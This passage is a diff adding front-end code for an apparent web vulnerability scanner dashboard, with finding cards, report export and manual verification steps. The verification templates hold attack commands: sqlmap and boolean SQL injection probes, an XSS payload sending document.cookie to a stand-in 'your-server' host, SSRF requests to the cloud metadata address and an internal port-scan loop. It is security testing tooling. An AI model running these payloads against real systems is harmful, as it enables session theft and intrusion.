+  ring.style.stroke=c>0?'var(--red)':h>0?'var(--orange)':m>0?'var(--purple)':'var(--green)';
+  ring.setAttribute('stroke-dasharray',`${fill} 132`);
+}
+
+// ── Verification steps per vuln type ──
+const VERIFY = {
+  sqli: (f)=>`<div class="verify-title">▶ Manual SQLi Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Reproduce in browser — append payload to the URL:<br>
+  <div class="verify-cmd">${esc(f.url)}?${esc(f.param)}=${esc(f.payload)}<button class="copy-cmd" onclick="cc(this,'${esc(f.url)}?${esc(f.param)}=${esc(f.payload)}')">copy</button></div></div>
+  <div><span class="step-n">2.</span>Confirm with sqlmap (authorised targets only):<br>
+  <div class="verify-cmd">sqlmap -u "${esc(f.url)}?${esc(f.param)}=1" -p ${esc(f.param)} --level=3 --risk=2 --batch<button class="copy-cmd" onclick="cc(this,'sqlmap -u \\'${esc(f.url)}?${esc(f.param)}=1\\' -p ${esc(f.param)} --level=3 --risk=2 --batch')">copy</button></div></div>
+  <div><span class="step-n">3.</span>Try boolean extraction — check if data is returned:<br>
+  <div class="verify-cmd">${esc(f.url)}?${esc(f.param)}=1' AND 1=1-- (should return data)<br>${esc(f.url)}?${esc(f.param)}=1' AND 1=2-- (should return empty/error)</div></div>
+  <div class="verify-note">Evidence from scanner: ${esc(f.evidence)}</div>
+</div>`,
+  xss: (f)=>`<div class="verify-title">▶ Manual XSS Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Open this URL in browser — an alert box should pop:<br>
+  <div class="verify-cmd">${esc(f.url)}?${esc(f.param)}=${encodeURIComponent(f.payload)}<button class="copy-cmd" onclick="cc(this,'${esc(f.url)}?${esc(f.param)}=${encodeURIComponent(f.payload)}')">copy</button></div></div>
+  <div><span class="step-n">2.</span>View page source (Ctrl+U) — search for your canary string:<br>
+  <div class="verify-cmd">Ctrl+U → Ctrl+F → search for the payload tag</div></div>
+  <div><span class="step-n">3.</span>Try a session-stealing payload to assess real impact:<br>
+  <div class="verify-cmd">&lt;script&gt;fetch('https://your-server/?c='+document.cookie)&lt;/script&gt;</div></div>
+  <div class="verify-note">Evidence: ${esc(f.evidence)}</div>
+</div>`,
+  ssrf: (f)=>`<div class="verify-title">▶ Manual SSRF Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Try cloud metadata directly:<br>
+  <div class="verify-cmd">curl -s "${esc(f.url)}" --data "${esc(f.param)}=http://169.254.169.254/latest/meta-data/"<button class="copy-cmd" onclick="cc(this,'curl -s \\'${esc(f.url)}\\' --data \\'${esc(f.param)}=http://169.254.169.254/latest/meta-data/\\'')">copy</button></div></div>
+  <div><span class="step-n">2.</span>Use Burp Collaborator or interactsh to detect OOB:<br>
+  <div class="verify-cmd">${esc(f.param)}=http://YOUR-COLLABORATOR-ID.oast.pro</div></div>
+  <div><span class="step-n">3.</span>Try internal port scanning:<br>
+  <div class="verify-cmd">for port in 22 80 443 3306 6379 8080; do curl -s "${esc(f.url)}?${esc(f.param)}=http://127.0.0.1:$port" | head -c 100; done</div></div>
+  <div class="verify-note">Evidence: ${esc(f.evidence)}</div>
+</div>`,
+  idor: (f)=>`<div class="verify-title">▶ Manual IDOR Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Create two accounts (A and B). Log in as A, note your ${esc(f.param)} value.</div>
+  <div><span class="step-n">2.</span>While logged in as A, access B's resource by changing the ID:<br>
+  <div class="verify-cmd">${esc(f.url)}?${esc(f.param)}=${esc(f.payload)}<button class="copy-cmd" onclick="cc(this,'${esc(f.url)}?${esc(f.param)}=${esc(f.payload)}')">copy</button></div></div>
+  <div><span class="step-n">3.</span>If you see B's data — IDOR confirmed. Also test with curl using A's session cookie:<br>
+  <div class="verify-cmd">curl -s -b "session=YOUR_COOKIE_A" "${esc(f.url)}?${esc(f.param)}=ACCOUNT_B_ID"</div></div>
+  <div class="verify-note">Evidence: ${esc(f.evidence)}</div>
+</div>`,
+  logic: (f)=>`<div class="verify-title">▶ Manual Business Logic Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Intercept the request in Burp Suite, modify the parameter:<br>
+  <div class="verify-cmd">${esc(f.param)} = ${esc(f.payload)}</div></div>
+  <div><span class="step-n">2.</span>Observe if order/transaction succeeds with negative or invalid value.</div>
+  <div><span class="step-n">3.</span>Check the resulting total/state in the application — did balance go negative? Was discount excessive?</div>
+  <div class="verify-cmd">curl -X POST "${esc(f.url)}" -d "${esc(f.param)}=${esc(f.payload)}" -b "session=YOUR_COOKIE"<button class="copy-cmd" onclick="cc(this,'curl -X POST \\'${esc(f.url)}\\' -d \\'${esc(f.param)}=${esc(f.payload)}\\' -b \\'session=YOUR_COOKIE\\'')">copy</button></div>
+  <div class="verify-note">Evidence: ${esc(f.evidence)}</div>
+</div>`,
+  headers: (f)=>`<div class="verify-title">▶ Manual Header Verification</div>
+<div class="verify-steps">
+  <div><span class="step-n">1.</span>Check headers directly with curl:<br>
+  <div class="verify-cmd">curl -sI "${esc(f.url)}"<button class="copy-cmd" onclick="cc(this,'curl -sI \\'${esc(f.url)}\\'')">copy</button></div></div>
+  <div><span class="step-n">2.</span>Or check online: <strong style="color:var(--acc)">securityheaders.com</strong> — paste your URL.</div>
+  <div><span class="step-n">3.</span>In browser DevTools → Network tab → click the page request → Response Headers panel.</div>
+  <div class="verify-note">Evidence: ${esc(f.evidence)}</div>
+</div>`,
+};
+
+// ── Finding cards ──
+const VCOLORS={sqli:'var(--c-sqli)',xss:'var(--c-xss)',ssrf:'var(--c-ssrf)',idor:'var(--c-idor)',logic:'var(--c-logic)',headers:'var(--c-headers)'};
+function addCard(f){
+  document.getElementById('fempty')?.remove();
+  document.getElementById('ftbar').style.display='flex';
+  const id='fc'+(++cardN);
+  const col=VCOLORS[f.type]||'var(--txt2)';
+  const el=document.createElement('div');
+  el.className='fc';el.dataset.severity=f.severity;
+  el.innerHTML=`
+<div class="fc-head" onclick="toggleFC('${id}')">
+  <div class="fc-stripe" style="background:${col}"></div>
+  <div class="fc-sev sev-${f.severity}">${f.severity.toUpperCase()}</div>
+  <div class="fc-info"><div class="fc-name">${esc(f.name)}</div><div class="fc-url">${esc(f.url)}</div></div>
+  <div class="fc-cwe">${esc(f.cwe||'')}</div>
+  <div class="fc-arr" id="arr-${id}">▾</div>
+</div>
+<div class="fc-body" id="${id}">
+  <div class="fc-grid">
+    <div class="fc-field full"><div class="ffl">URL</div><div class="ffv acc">${esc(f.url)}</div></div>
+    <div class="fc-field"><div class="ffl">PARAMETER</div><div class="ffv warn">${esc(f.param||'—')}</div></div>
+    <div class="fc-field"><div class="ffl">CWE</div><div class="ffv">${esc(f.cwe||'?')}</div></div>
+    <div class="fc-field full"><div class="ffl">PAYLOAD</div><div class="payload-box">${esc(f.payload||'—')}</div></div>
+    <div class="fc-field full"><div class="ffl">EVIDENCE (CONFIRMED BY SCANNER)</div><div class="ffv">${esc(f.evidence||'—')}</div></div>
+    <div class="fc-field full"><div class="ffl">DESCRIPTION</div><div class="ffv">${esc(f.description||'')}</div></div>
+    <div class="fc-field full"><div class="ffl">REMEDIATION</div><div class="ffv grn">${esc(f.remediation||'')}</div></div>
+  </div>
+  <button class="verify-btn" onclick="toggleVerify('vp-${id}')">
+    <svg width="11" height="11" viewBox="0 0 11 11" fill="none"><circle cx="5.5" cy="5.5" r="4" stroke="currentColor" stroke-width="1.2"/><path d="M5.5 3.5v2.5l1.5 1" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>
+    MANUAL VERIFICATION STEPS
+  </button>
+  <div class="verify-panel" id="vp-${id}">${(VERIFY[f.type]||VERIFY.headers)(f)}</div>
+</div>`;
+  document.getElementById('fcont').appendChild(el);
+  if(activeFilter!=='all'&&f.severity!==activeFilter)el.style.display='none';
+  document.getElementById('tab-findings').scrollTop=9999;
+}
+function toggleFC(id){
+  const b=document.getElementById(id),a=document.getElementById('arr-'+id);
+  b.classList.toggle('open');a.classList.toggle('open');
+}
+function toggleVerify(id){document.getElementById(id).classList.toggle('open')}
+function cc(btn,txt){navigator.clipboard.writeText(txt).then(()=>{btn.textContent='✓';setTimeout(()=>btn.textContent='copy',1500)})}
+function filt(sev,btn){
+  activeFilter=sev;
+  document.querySelectorAll('.fpill').forEach(p=>p.classList.remove('active'));btn.classList.add('active');
+  document.querySelectorAll('.fc').forEach(c=>{c.style.display=(sev==='all'||c.dataset.severity===sev)?'':' none'});
+}
+
+// ── Clear ──
+function clearAll(r=true){
+  findings=[];reqCount=0;cardN=0;logReady=false;activeFilter='all';
+  document.getElementById('conLines').innerHTML='<div class="empty-state"><svg viewBox="0 0 36 36" fill="none"><rect x="3" y="6" width="30" height="24" rx="2" stroke="currentColor" stroke-width="1.5"/><path d="M9 13l4 4-4 4M17 21h7" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg><p>CONSOLE OUTPUT APPEARS HERE</p></div>';
+  document.getElementById('fcont').innerHTML='<div class="empty-state" id="fempty"><svg viewBox="0 0 48 48" fill="none"><circle cx="24" cy="24" r="20" stroke="currentColor" stroke-width="1.5"/><path d="M24 16v9M24 30v1" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg><p>NO CONFIRMED VULNERABILITIES YET</p></div>';
+  document.getElementById('ftbar').style.display='none';
+  document.getElementById('repOut').textContent='// Run a scan first, then click GENERATE REPORT.';
+  document.getElementById('pFill').style.width='0%';
+  document.getElementById('pFill').className='prog-fill';
+  document.getElementById('pPct').textContent='0%';
+  document.getElementById('pLbl').innerHTML='<em>——</em> Ready';
+  document.getElementById('actTxt').textContent='No active scan';
+  document.getElementById('actTxt').className='act-txt idle';
+  document.getElementById('ringFill').setAttribute('stroke-dasharray','0 132');
+  setStatus('','READY');updateStats();
+}
+
+// ── Tab ──
+function switchTab(name,el){
+  document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+  if(el)el.classList.add('active');
+  else document.querySelectorAll('.tab').forEach(t=>{if(t.textContent.includes(name.toUpperCase()))t.classList.add('active')});
+  document.querySelectorAll('.tab-pane').forEach(p=>p.classList.remove('active'));
+  document.getElementById('tab-'+name).classList.add('active');
+}
+
+// ── Report ──
+async function genReport(){
+  if(!findings.length){alert('Run a scan first.');return;}
+  document.getElementById('repOut').textContent='// Generating report...';
+  const r=await fetch('/api/report',{method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({target:document.getElementById('targetUrl').value,findings})});
+  const d=await r.json();
+  document.getElementById('repOut').textContent=d.report||'Error generating report.';
+}
+function copyRep(){navigator.clipboard.writeText(document.getElementById('repOut').innerText).then(()=>alert('Copied!'))}
+function dlRep(){const a=document.createElement('a');a.href=URL.createObjectURL(new Blob([document.getElementById('repOut').innerText],{type:'text/plain'}));a.download=`dasthawk-${new Date().toISOString().slice(0,10)}.txt`;a.click()}
+function exportJSON(){if(!findings.length){alert('No findings.');return;}const a=document.createElement('a');a.href=URL.createObjectURL(new Blob([JSON.stringify({target:document.getElementById('targetUrl').value,date:new Date().toISOString(),findings},null,2)],{type:'application/json'}));a.download=`dasthawk-${new Date().toISOString().slice(0,10)}.json`;a.click()}
+function esc(s){return String(s||'').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')}
+</script>
+</body>
+</html>
